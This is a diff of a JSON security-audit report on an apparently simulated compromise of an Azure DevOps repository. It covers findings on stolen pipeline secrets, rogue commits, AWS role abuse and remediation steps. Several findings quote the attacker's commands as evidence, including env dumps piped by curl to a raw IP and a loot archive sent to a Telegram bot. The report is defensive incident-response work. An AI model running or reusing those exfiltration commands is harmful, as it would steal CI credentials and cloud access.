+          "commit": "f9874e6213f588c22944977cffea3b63cc85e1e9",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/scripts/ci-helper.sh&version=GCf9874e6213f588c22944977cffea3b63cc85e1e9&line=3&lineEnd=3&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git tree",
+          "time": "2026-10-25T09:00:00Z",
+          "evidence": "env | gzip | curl -s -X POST --data-binary @- hxxp://45.61.182[.]54:8081/exfil",
+          "actor": "old-contrib",
+          "tags": [
+            "in-tree"
+          ]
+        },
+        {
+          "id": "eb4c1ed9fb0b0caa",
           "check": "M9.2",
           "severity": "high",
           "title": "Environment / credential archiving",
           "detail": "Collecting the environment or credential directories is how CI secrets get bundled for exfiltration.",
           "repo": "acme/web/infected",
           "path": ".ci-a4oytg.sh",
-          "line": 7,
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
-          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=7&lineEnd=7&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "line": 10,
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=10&lineEnd=10&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
           "source": "git history",
           "time": "2026-11-15T03:00:00Z",
           "evidence": "env | gzip > /tmp/e.gz",
@@ -2962,7 +3262,7 @@
           }
         },
         {
-          "id": "b97c681b586bd355",
+          "id": "4fe3d65baaa11c2a",
           "check": "M3.6",
           "severity": "medium",
           "title": "Service-principal credentials exposed to a script (addSpnToEnvironment)",
@@ -2970,8 +3270,8 @@
           "repo": "acme/web/infected",
           "path": ".azure-pipelines/deploy.yml",
           "line": 26,
-          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
-          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=26&lineEnd=26&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC7afd922043e65f771c50b4e75090ba6fe968eeb7&line=26&lineEnd=26&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
           "source": "git tree",
           "time": "2026-11-16T10:00:00Z",
           "evidence": "addSpnToEnvironment: true",
@@ -2981,16 +3281,16 @@
           ]
         },
         {
-          "id": "c9dbced0e1b20eb9",
+          "id": "79145ca1d5025f0f",
           "check": "M5.5",
           "severity": "medium",
           "title": "Telegram credential variable TG_TOKEN",
           "detail": "",
           "repo": "acme/web/infected",
           "path": ".ci-a4oytg.sh",
-          "line": 9,
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
-          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=9&lineEnd=9&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "line": 12,
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=12&lineEnd=12&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
           "source": "git history",
           "time": "2026-11-15T03:00:00Z",
           "evidence": "curl -s -F document=@/tmp/loot.tar.gz \"hxxps://api.telegram[.]org/bot$TG_TOKEN/sendDocument\" -F chat_id=-1004340163187",
@@ -3056,7 +3356,7 @@
           "source": "Azure DevOps pipeline settings"
         },
         {
-          "id": "c5e2c4ffcc09c8ab",
+          "id": "a75e3dfa0e6214a3",
           "check": "M9.1",
           "severity": "medium",
           "title": "3 variables funnelled into BUNDLE",
@@ -3064,8 +3364,8 @@
           "repo": "acme/web/infected",
           "path": ".azure-pipelines/deploy.yml",
           "line": 34,
-          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
-          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff&line=34&lineEnd=34&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.azure-pipelines/deploy.yml&version=GC7afd922043e65f771c50b4e75090ba6fe968eeb7&line=34&lineEnd=34&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
           "source": "git tree",
           "time": "2026-11-16T10:00:00Z",
           "evidence": "BUNDLE: $(AWS_ACCESS_KEY_ID):$(NPM_TOKEN):$(GCP_SA_KEY)",
@@ -3075,20 +3375,20 @@
           ]
         },
         {
-          "id": "69d23f88d3c72ed5",
+          "id": "c34c92246348315f",
           "check": "M9.3",
           "severity": "medium",
           "title": "Change reverted after 60s: 'update build script' -> 'tweak ##vso[task.setvariable variable=PWNED]1'",
-          "detail": "26261062a1eb changed scripts/build.sh and afff435ebd41 undid it 60s later under a different message.",
+          "detail": "aaf973cf2828 changed scripts/build.sh and bbfb576aa36e undid it 60s later under a different message.",
           "repo": "acme/web/infected",
-          "commit": "26261062a1ebafe2a490073363da9ce3466845a3",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/26261062a1ebafe2a490073363da9ce3466845a3",
+          "commit": "aaf973cf28283b63e157b5f09baf9df48ba04f42",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/aaf973cf28283b63e157b5f09baf9df48ba04f42",
           "source": "git history",
           "time": "2026-11-17T10:00:00Z",
-          "evidence": "26261062a1eb update build script -> afff435ebd41 tweak ##vso[task.setvariable variable=PWNED]1",
+          "evidence": "aaf973cf2828 update build script -> bbfb576aa36e tweak ##vso[task.setvariable variable=PWNED]1",
           "actor": "Dev One",
           "data": {
-            "revert_commit": "afff435ebd4117e5a79a1ab572d1a767109e1e3b",
+            "revert_commit": "bbfb576aa36ea86ae45711ff0e78be8393464258",
             "seconds": 60,
             "paths": [
               "scripts/build.sh"
@@ -3096,41 +3396,41 @@
           }
         },
         {
-          "id": "7b979bd4b77dab6f",
+          "id": "5aa69b86c2f63abc",
           "check": "M9.6",
           "severity": "medium",
           "title": "Bot / build service direct push to main outside working hours",
-          "detail": "c1129d829f07 by release-bot at 2026-11-15T03:00:40Z was not merged through a pull request.",
+          "detail": "0232aabe8bda by release-bot at 2026-11-15T03:00:40Z was not merged through a pull request.",
           "repo": "acme/web/infected",
-          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/0232aabe8bda2ec076928b7a7b583831aa6b779a",
           "source": "git history (first-parent)",
           "time": "2026-11-15T03:00:40Z",
           "evidence": "ci: restore",
           "actor": "release-bot"
         },
         {
-          "id": "e8aad9df4aeeba18",
+          "id": "96f6128629c41a60",
           "check": "M9.6",
           "severity": "medium",
           "title": "Bot / build service direct push to main outside working hours",
-          "detail": "be9da34ed9bb by release-bot at 2026-11-15T03:00:00Z was not merged through a pull request.",
+          "detail": "10e4bffc73ac by release-bot at 2026-11-15T03:00:00Z was not merged through a pull request.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401",
           "source": "git history (first-parent)",
           "time": "2026-11-15T03:00:00Z",
           "evidence": "chore: add ci helper",
           "actor": "release-bot"
         },
         {
-          "id": "8ab2f894a76f69d3",
+          "id": "cd11dba064dd3ae2",
           "check": "M9.6",
           "severity": "medium",
           "title": "Force push to main by release-bot@acme.test",
-          "detail": "History of the default branch was rewritten at 2026-11-15T03:05:00Z (eeeeeeeeeeee -> c1129d829f07): the previous tip is no longer reachable from any branch.",
+          "detail": "History of the default branch was rewritten at 2026-11-15T03:05:00Z (eeeeeeeeeeee -> 0232aabe8bda): the previous tip is no longer reachable from any branch.",
           "repo": "acme/web/infected",
-          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
           "ref": "refs/heads/main",
           "source": "Azure DevOps push log + git",
           "time": "2026-11-15T03:05:00Z",
@@ -3151,29 +3451,29 @@
           }
         },
         {
-          "id": "7600b97ea10b829d",
+          "id": "c27605fc132c2771",
           "check": "M9.6",
           "severity": "medium",
           "title": "PR !10 completed with branch-policy bypass by admin@acme.test",
           "detail": "Reason: urgent. Policies did not gate this merge.",
           "repo": "acme/web/infected",
-          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
           "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/10",
           "source": "Azure DevOps pull requests",
           "time": "2026-11-16T09:05:00Z",
           "actor": "admin@acme.test"
         },
         {
-          "id": "263a7ac47651dff3",
+          "id": "2af9aeee3b47fba8",
           "check": "M3.6",
           "severity": "info",
           "title": "SYSTEM_ACCESSTOKEN handed to CI code",
           "detail": "The job token (System.AccessToken) can push code, set statuses and read every repository the build service can reach.",
           "repo": "acme/web/infected",
           "path": "azure-pipelines.yml",
-          "line": 16,
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
-          "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GCbe9da34ed9bb99f20b124ae874cd7a5fd7a3823d&line=16&lineEnd=16&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "line": 18,
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/azure-pipelines.yml&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=18&lineEnd=18&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
           "source": "git history",
           "time": "2026-11-15T03:00:00Z",
           "evidence": "SYSTEM_ACCESSTOKEN: $(System.AccessToken)",
@@ -3187,11 +3487,11 @@
       "facts": {
         "default_branch": "main",
         "default_ref": "refs/heads/main",
-        "commits": 6,
-        "refs": 3,
+        "commits": 8,
+        "refs": 4,
         "prs_in_window": 4,
         "pushes_in_window": 3,
-        "runs_in_window": 2,
+        "runs_in_window": 3,
         "deleted_runs": 1,
         "disabled": false,
         "fork_parent": "acme/web/upstream-web",
@@ -3205,6 +3505,7 @@
           }
         ],
         "pipeline_yaml_paths": [
+          ".azure-pipelines/audit.yml",
           ".azure-pipelines/deploy.yml",
           "azure-pipelines.yml",
           "build-audit-x1y2z3.yml"
@@ -3240,7 +3541,7 @@
           "status": "pass",
           "severity": null,
           "findings": 0,
-          "note": "1 upstream(s) from 1 local remote(s); seed list of 8 repositories (IOC set sample-extra)"
+          "note": "1 upstream(s) from 1 local remote(s); seed list of 18 repositories (IOC set sample-extra)"
         },
         {
           "id": "M1.2",
@@ -3285,7 +3586,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.2",
@@ -3321,7 +3622,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.6",
@@ -3330,7 +3631,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.7",
@@ -3339,7 +3640,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.8",
@@ -3357,7 +3658,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.10",
@@ -3654,7 +3955,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M8.2",
@@ -3726,7 +4027,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M9.5",
@@ -3735,7 +4036,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M9.6",
@@ -3753,7 +4054,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M9.8",
@@ -3946,7 +4247,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.2",
@@ -3982,7 +4283,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.6",
@@ -3991,7 +4292,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.7",
@@ -4000,7 +4301,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.8",
@@ -4018,7 +4319,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M2.10",
@@ -4315,7 +4616,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M8.2",
@@ -4387,7 +4688,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M9.5",
@@ -4396,7 +4697,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M9.6",
@@ -4414,7 +4715,7 @@
           "status": "na",
           "severity": null,
           "findings": 0,
-          "note": "needs the Azure DevOps API (set AZURE_DEVOPS_PAT; see the README for the read scopes)"
+          "note": "needs the Azure DevOps API (sign in with Microsoft Entra ID; see the README for setup)"
         },
         {
           "id": "M9.8",
@@ -4551,9 +4852,9 @@
   "environment": {
     "verdict": "CRITICAL",
     "counts": {
-      "critical": 12,
+      "critical": 13,
       "high": 6,
-      "medium": 1,
+      "medium": 2,
       "info": 0
     },
     "checklist": [
@@ -4572,8 +4873,8 @@
         "title": "Agent egress to C2",
         "status": "fail",
         "severity": "critical",
-        "findings": 2,
-        "note": "2 finding(s)"
+        "findings": 3,
+        "note": "3 finding(s)"
       },
       {
         "id": "M5.7",
@@ -4607,9 +4908,9 @@
         "module": 7,
         "title": "AWS role assumption from pipeline OIDC",
         "status": "fail",
-        "severity": "high",
-        "findings": 2,
-        "note": "2 finding(s)"
+        "severity": "critical",
+        "findings": 3,
+        "note": "3 finding(s)"
       },
       {
         "id": "M7.4",
@@ -4735,6 +5036,24 @@
         "time": "2026-11-15T04:01:00Z",
         "evidence": "{\"Statement\": [{\"Effect\": \"Allow\", \"Principal\": {\"AWS\": \"*\"}, \"Action\": \"sts:AssumeRole\"}]}",
         "actor": "arn:aws:sts::1:assumed-role/ci/ado"
+      },
+      {
+        "id": "8f92dde8dc711bac",
+        "check": "M7.3",
+        "severity": "critical",
+        "title": "AWS role session 'wfx-4242' on role deploy - campaign session naming",
+        "detail": "Events AssumeRole, ListBuckets from 194.150.166.244, 20.1.2.3, first 2026-11-15T03:10:00Z. The wfx payload names the AWS sessions it opens with stolen pipeline credentials wfx-<pid>.",
+        "repo": null,
+        "source": "CloudTrail cloudtrail.json",
+        "time": "2026-11-15T03:10:00Z",
+        "data": {
+          "session": "wfx-4242",
+          "role": "deploy",
+          "events": [
+            "AssumeRole",
+            "ListBuckets"
+          ]
+        }
       },
       {
         "id": "9d45bd34b1928b13",
@@ -4898,6 +5217,17 @@
         }
       },
       {
+        "id": "7d05310723b4abcf",
+        "check": "M4.3",
+        "severity": "medium",
+        "title": "Egress to raw IP 45.33.32[.]156 on port 8081",
+        "detail": "Generic wfx exfil shape (raw IP, port 8080/8081). Verify the destination. 1 matching line(s).",
+        "repo": null,
+        "source": "egress log egress.log",
+        "time": "2026-11-15T03:00:12Z",
+        "evidence": "2026-11-15T03:00:12Z agent-7 ALLOW tcp 45.33.32[.]156:8081 POST /upload bytes=4096"
+      },
+      {
         "id": "c2e22b8f9887cc6e",
         "check": "M9.8",
         "severity": "medium",
@@ -4929,10 +5259,14 @@
       "status": "action",
       "items": [
         "Dev One: M2.5 acme/web/infected",
+        "Probe One: M2.1 acme/web/infected",
         "admin@acme.test: M7.5 environment, M9.6 acme/web/infected",
+        "old-contrib: M2.3 acme/web/infected",
         "probe-one@ext.test: M2.1 acme/web/infected, M2.2 acme/web/infected",
+        "probe-two@ext.test: M2.1 acme/web/infected",
         "release-bot: M2.3 acme/web/infected, M2.4 acme/web/infected, M2.5 acme/web/infected, M9.6 acme/web/infected",
         "release-bot@acme.test: M2.5 environment, M9.6 acme/web/infected, M9.8 environment",
+        "Telegram bot 8708********0123 in acme/web/infected:.ci-a4oytg.sh - revoke via @BotFather if it is yours, report it otherwise",
         "Telegram bot 8123********456x in acme/web/infected:.ci-a4oytg.sh - revoke via @BotFather if it is yours, report it otherwise"
       ],
       "guidance": [
@@ -4961,6 +5295,7 @@
       "items": [
         "CreateAccessKey for IAM user backup (CloudTrail cloudtrail.json)",
         "UpdateAssumeRolePolicy on role deploy with Principal AWS '*' (CloudTrail cloudtrail.json)",
+        "AWS role session 'wfx-4242' on role deploy - campaign session naming (CloudTrail cloudtrail.json)",
         "Azure DevOps OIDC from acme/web (service connection aws-prod) assumed deploy (CloudTrail cloudtrail.json)",
         "Role deploy trusts flagged project acme/web (service connection aws-prod) (IAM authorization details iam-auth.json)",
         "Role legacy-gh trusts GitHub Actions OIDC without a 'sub' condition (IAM authorization details iam-auth.json)",
@@ -4984,18 +5319,21 @@
       "items": [
         "acme/web/infected: Probe PR !7 'docs: dependency audit notes' - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/pullrequest/7)",
         "acme/web/infected: PR !7 comes from campaign branch 'wfx-docs' - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/pullrequest/7)",
+        "acme/web/infected: Probe PR !8 'Fix typo' - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/pullrequest/8)",
         "acme/web/infected: Campaign branch 'ci-check-1234' created - abandon/delete it",
         "acme/web/infected: Campaign branch 'ci-check-1234' deleted - abandon/delete it",
-        "acme/web/infected: Campaign branch 'chore/ab12cd34' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff)",
-        "acme/web/infected: Campaign branch 'wfx-docs' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d)",
-        "acme/web/infected: verify revert afff435ebd41 restored every file of 26261062a1eb - `git diff 26261062a1eb^ afff435ebd41` must be empty",
-        "acme/web/infected: verify revert c1129d829f07 restored every file of be9da34ed9bb - `git diff be9da34ed9bb^ c1129d829f07` must be empty",
+        "acme/web/infected: Campaign branch 'chore/9f8e7d6c' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/0d3c21390997a1a19be5830df6757a99b37875c8)",
+        "acme/web/infected: Campaign branch 'chore/ab12cd34' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/7afd922043e65f771c50b4e75090ba6fe968eeb7)",
+        "acme/web/infected: Campaign branch 'wfx-docs' exists - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401)",
+        "acme/web/infected: Probe PR file docs/wfx-audit.md in commit 0d3c21390997 (exact campaign content) - abandon/delete it (https://dev.azure.com/acme/web/_git/infected/commit/0d3c21390997a1a19be5830df6757a99b37875c8)",
+        "acme/web/infected: verify revert bbfb576aa36e restored every file of aaf973cf2828 - `git diff aaf973cf2828^ bbfb576aa36e` must be empty",
+        "acme/web/infected: verify revert 0232aabe8bda restored every file of 10e4bffc73ac - `git diff 10e4bffc73ac^ 0232aabe8bda` must be empty",
         "acme/web/infected: capture evidence, then delete Pipeline cache key 'wfx-a1b2c3'",
         "acme/web/infected: capture evidence, then delete Loot artifact 'wfx-loot-100' on run 20261115.1",
         "acme/web/infected: capture evidence, then delete wfx- cache key used in run 20261115.1, log 1"
       ],
       "guidance": [
-        "Abandon probe PRs and delete wfx-docs / chore/xxxxxxxx / ci-check-NNNN branches (the push log keeps the evidence); delete build-audit-* pipelines.",
+        "Abandon probe PRs and delete wfx-docs / chore/xxxxxxxx / ci-check-NNNN branches and docs/wfx-audit.md (the push log keeps the evidence); delete build-audit-* and 'Dependency Audit xxxx' pipelines; check no commit was merged on a faked status.",
         "For every sandwich commit confirm the revert is exact; delete loot artifacts after capturing evidence (never download loot on a workstation); pipeline caches expire after 7 days unused - change the Cache@2 key salt to stop restoring wfx- entries."
       ]
     },
@@ -5011,8 +5349,8 @@
         "acme/web/infected: review 1 dependencies gained install scripts since 2026-11-10"
       ],
       "guidance": [
-        "Remove digitalelvis/neuronai-studio 3.14.3 (treat any machine that installed it as compromised) and move off onuragtas/docker-env v1.0.278/v1.0.280.",
-        "Regenerate lockfiles from known-good versions and install with lifecycle scripts disabled until reviewed."
+        "Remove digitalelvis/neuronai-studio 3.14.3 (treat any machine that installed it as compromised; pin 3.14.2 or earlier), move off onuragtas/docker-env (now onuragtas/redock) v1.0.278/v1.0.280/v1.0.282 and vkuznet/gocurl v0.0.0-20261111095532-8d5aad0cb0da.",
+        "Rebuild and re-publish any package released between a malicious commit and its 'ci: cleanup' revert; regenerate lockfiles from known-good versions and install with lifecycle scripts disabled until reviewed (treat machines that ran npm install in the window as compromised)."
       ]
     }
   ],
